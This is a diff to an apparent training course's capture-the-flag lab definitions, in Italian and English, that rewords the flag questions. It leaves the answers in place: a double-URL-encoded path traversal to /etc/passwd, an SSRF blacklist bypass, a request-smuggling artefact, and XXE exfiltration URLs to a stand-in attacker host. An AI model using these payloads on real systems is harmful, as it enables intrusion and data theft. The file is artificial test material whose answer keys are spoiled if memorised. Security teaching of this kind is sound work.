@@ -1868,7 +1868,7 @@
           skillIdx: [7, 8],
           knowledgeIdx: [3, 9],
           flags: [
-            { question: "L'endpoint di download foto di meridian-web01 accetta un parametro filename, blocca '../' scritto in chiaro, ma poi esegue una seconda decodifica URL sull'input prima di usarlo. Quale valore, assegnato al parametro filename, sfrutta questo doppio passaggio per raggiungere /etc/passwd?", flag: "FLAG{..%252f..%252f..%252fetc/passwd}" },
+            { question: "Scrivi il valore esatto del parametro filename con cui sei riuscito a farti consegnare un file fuori dalla cartella delle foto.", flag: "FLAG{..%252f..%252f..%252fetc/passwd}" },
             { question: "Nel contenuto di /etc/passwd che ottieni, quale account di sistema ha una shell interattiva (/bin/bash) quando invece dovrebbe averne una non interattiva, rendendo più pericoloso un eventuale accesso futuro a quell'account?", flag: "FLAG{www-data}" },
             { question: "Confrontando questo finding con una variante dello stesso endpoint che avesse permesso anche la scrittura di file arbitrari sul server, oltre alla Confidentiality già persa qui, quale altra proprietà della CIA triad verrebbe coinvolta?", flag: "FLAG{INTEGRITY}" }
           ],
@@ -1884,7 +1884,7 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "Il gateway stock-api di Meridian inoltra la richiesta solo se host e percorso non corrispondono a una blacklist interna. Quale valore, assegnato al parametro stockApi, raggiunge comunque il pannello riservato al reparto IT?", flag: "FLAG{http://127.1/magazzino-%2569nterno}" },
+            { question: "Scrivi il valore esatto del parametro stockApi con cui sei riuscito ad aprire il pannello interno.", flag: "FLAG{http://127.1/magazzino-%2569nterno}" },
             { question: "Una volta dentro il pannello interno, quale credenziale di servizio trovi esposta?", flag: "FLAG{sk_stock_7f3a9c2b}" },
             { question: "Se quell'endpoint, oltre a leggere, avesse permesso anche di inondare di richieste un sistema interno, quale proprietà della CIA triad entrerebbe in gioco, oltre alla Confidentiality già persa qui?", flag: "FLAG{AVAILABILITY}" }
           ],
@@ -1900,7 +1900,7 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "Mandi la stessa richiesta due volte sulla stessa connessione a meridian-web01. Quale metodo HTTP, inesistente, il back-end riceve come inizio della seconda richiesta?", flag: "FLAG{GPOST}" },
+            { question: "Nella seconda risposta che hai ricevuto, scrivi il nome del metodo che compare nel messaggio di errore del server.", flag: "FLAG{GPOST}" },
             { question: "La risposta di errore rivela quale dei due server ha davvero elaborato la richiesta malformata. Quale valore ha l'header Server in quella risposta?", flag: "FLAG{Apache/2.4.18 (Ubuntu)}" },
             { question: "Questo disaccordo permette al back-end di eseguire contenuto che l'utente non ha mai davvero inviato in quella forma. Quale proprietà della CIA triad viene violata, diversa da Confidentiality e Availability già viste negli altri lab?", flag: "FLAG{INTEGRITY}" }
           ],
@@ -1916,9 +1916,9 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "Scrivi e ospiti sul tuo Kali un file .dtd che, una volta caricato da Meridian, lo porta a spedirti il contenuto di /etc/meridian/node-id incollato in una richiesta. Quale URL usi come destinazione di quella richiesta?", flag: "FLAG{http://198.51.100.50:8000/?x=%file;}" },
-            { question: "Intercetti con Burp Proxy la richiesta POST di \"Controllo disponibilità\" e la mandi a Repeater. Quale URL aggiungi alla richiesta per far scaricare al server il tuo DTD?", flag: "FLAG{http://198.51.100.50:8000/malicious.dtd}" },
-            { question: "Controlli il log del tuo server in ascolto dopo l'invio. Quale valore arriva nella richiesta GET generata dal server Meridian?", flag: "FLAG{meridian-web01}" }
+            { question: "Qual è il percorso assoluto del file che il server legge durante l'attacco?", flag: "FLAG{/etc/meridian/node-id}" },
+            { question: "Nel log del tuo listener, quale indirizzo IP ha scaricato il DTD?", flag: "FLAG{203.0.113.10}" },
+            { question: "Qual è il contenuto del file esfiltrato?", flag: "FLAG{meridian-web01}" }
           ],
           difficulty: "Avanzato",
           duration: "~2h-2.5h"
@@ -3595,7 +3595,7 @@
           skillIdx: [7, 8],
           knowledgeIdx: [3, 9],
           flags: [
-            { question: "meridian-web01's photo-download endpoint accepts a filename parameter, blocks a literal '../', but then performs a second URL-decode on the input before using it. Which value, assigned to the filename parameter, exploits this double pass to reach /etc/passwd?", flag: "FLAG{..%252f..%252f..%252fetc/passwd}" },
+            { question: "Write the exact value of the filename parameter you used to get a file served from outside the photos folder.", flag: "FLAG{..%252f..%252f..%252fetc/passwd}" },
             { question: "In the contents of /etc/passwd you retrieve, which system account has an interactive shell (/bin/bash) when it should have a non-interactive one, making any future compromise of that account more dangerous?", flag: "FLAG{www-data}" },
             { question: "Comparing this finding with a variant of the same endpoint that had also allowed arbitrary file writes on the server, which other property of the CIA triad would be involved, beyond the Confidentiality already lost here?", flag: "FLAG{INTEGRITY}" }
           ],
@@ -3611,7 +3611,7 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "Meridian's stock-api gateway only forwards the request if the host and path don't match an internal blacklist. Which value, assigned to the stockApi parameter, still reaches the panel reserved for the IT department?", flag: "FLAG{http://127.1/magazzino-%2569nterno}" },
+            { question: "Write the exact value of the stockApi parameter you used to open the internal panel.", flag: "FLAG{http://127.1/magazzino-%2569nterno}" },
             { question: "Once inside the internal panel, which service credential do you find exposed?", flag: "FLAG{sk_stock_7f3a9c2b}" },
             { question: "If that endpoint, besides reading, had also allowed flooding an internal system with requests, which other property of the CIA triad would come into play, beyond the Confidentiality already lost here?", flag: "FLAG{AVAILABILITY}" }
           ],
@@ -3627,7 +3627,7 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "You send the same request twice over the same connection to meridian-web01. Which non-existent HTTP method does the back-end receive as the start of the second request?", flag: "FLAG{GPOST}" },
+            { question: "In the second response you received, write the name of the method that appears in the server's error message.", flag: "FLAG{GPOST}" },
             { question: "The error response reveals which of the two servers actually processed the malformed request. What's the Server header's value in that response?", flag: "FLAG{Apache/2.4.18 (Ubuntu)}" },
             { question: "This disagreement lets the back-end execute content the user never actually sent in that form. Which CIA triad property is violated, other than Confidentiality and Availability already seen in the other labs?", flag: "FLAG{INTEGRITY}" }
           ],
@@ -3643,9 +3643,9 @@
           skillIdx: [7, 8, 9],
           knowledgeIdx: [4, 9],
           flags: [
-            { question: "You write and host a .dtd file on your Kali that, once loaded by Meridian, makes it send you the contents of /etc/meridian/node-id pasted into a request. Which URL do you use as that request's destination?", flag: "FLAG{http://198.51.100.50:8000/?x=%file;}" },
-            { question: "You intercept the POST request for \"Check availability\" with Burp Proxy and send it to Repeater. Which URL do you add to the request to make the server download your DTD?", flag: "FLAG{http://198.51.100.50:8000/malicious.dtd}" },
-            { question: "You check your listening server's log after sending it. Which value arrives in the GET request generated by the Meridian server?", flag: "FLAG{meridian-web01}" }
+            { question: "What is the absolute path of the file the server reads during the attack?", flag: "FLAG{/etc/meridian/node-id}" },
+            { question: "In your listener's log, which IP address downloaded the DTD?", flag: "FLAG{203.0.113.10}" },
+            { question: "What is the content of the exfiltrated file?", flag: "FLAG{meridian-web01}" }
           ],
           difficulty: "Advanced",
           duration: "~2h-2.5h"
